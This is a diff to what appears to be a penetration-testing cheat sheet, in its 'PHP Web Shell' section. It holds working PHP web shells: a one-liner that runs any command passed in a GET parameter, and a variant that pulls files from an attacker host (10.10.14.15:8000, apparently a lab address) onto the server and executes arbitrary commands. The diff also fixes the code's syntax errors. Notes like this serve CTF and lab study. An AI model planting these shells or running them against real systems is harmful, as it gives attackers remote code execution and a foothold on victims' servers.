@@ -87,16 +87,20 @@ __PHP Web Shell__
 ```php
 <?php echo shell_exec($_GET['cmd']); ?>
 
-# Windows version (first part is for file upload)
+# Windows version, can be used by referencing $phpCode variable
+# File upload
+$phpCode = <<< 'EOD'
 <?php
 if (isset($_REQUEST['fupload'])) {
-   file_put_contents($_REQUEST['fupload'], file_get_contents("http://[My IP address]:[Port where files will be hosted]/" . $_REQUEST['fupload']
+   file_put_contents($_REQUEST['fupload'], file_get_contents("http://10.10.14.15:8000/" . $_REQUEST['fupload']));
 };
 # RCE
 if (isset($_REQUEST['fexec'])) {
-   echo "<pre>" . shell_exec($_REQUEST['fexec']) . "</pre>;
+   echo "<pre>" . shell_exec($_REQUEST['fexec']) . "</pre>";
 };
 ?>
+EOD;
+
 ```
 
 __Reverse Shells__
